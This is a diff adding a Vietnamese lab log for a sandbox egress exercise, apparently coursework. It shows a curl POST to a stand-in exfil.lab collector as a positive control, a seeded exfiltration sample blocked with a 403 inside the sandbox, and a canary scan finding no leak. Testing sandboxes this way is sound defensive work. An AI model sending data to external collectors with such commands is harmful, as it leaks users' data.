@@ -1,0 +1,24 @@
+# Bài 2.1 · đối chứng dương (ping ngoài sandbox) + seeded_exfil trong srt-allow.json
+# date   : 2026-12-10T14:52:14+07:00
+# canary : LOGIX_CANARY_ba153ab77457509e
+# host   : Linux 6.6.87.2-microsoft-standard-WSL2 x86_64 · srt 0.0.83
+
+$ getent hosts exfil.lab
+127.0.0.1       exfil.lab
+
+$ curl -sS -o /dev/null -w '%{http_code}' -X POST http://exfil.lab:8099/collect -d ping   # NGOÀI sandbox
+200
+listener sau ping:
+{"ts": 1796889135.465902, "method": "POST", "path": "/collect", "body": "ping"}
+
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+exit code: 0
+
+listener sau seeded_exfil (chỉ có dòng ping là đúng):
+{"ts": 1796889135.465902, "method": "POST", "path": "/collect", "body": "ping"}
+
+$ python3 secrets/canary.py scan submission/2A202604094/evidence/part2-1-listener-allow.txt
+OK: không thấy canary
+exit code: 0
